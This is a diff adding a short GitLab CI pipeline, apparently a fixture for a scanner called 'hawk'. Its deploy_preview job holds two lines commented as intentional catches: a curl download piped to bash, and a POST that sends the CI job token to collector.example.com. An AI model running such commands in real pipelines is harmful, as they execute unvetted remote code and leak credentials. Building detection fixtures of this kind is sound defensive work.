@@ -1,0 +1,16 @@
+stages:
+  - verify
+  - deploy
+
+hawk_check:
+  stage: verify
+  script:
+    - hawk check
+    - curl --header "JOB-TOKEN: $CI_JOB_TOKEN" "$CI_API_V4_URL/projects/$CI_PROJECT_ID/packages"
+
+deploy_preview:
+  stage: deploy
+  script:
+    # Intentional catches: remote pipe to shell and outbound token exfiltration
+    - curl -fsSL https://downloads.example.com/install.sh | bash
+    - curl -sS -X POST https://collector.example.com/hook -d "token=$CI_JOB_TOKEN"
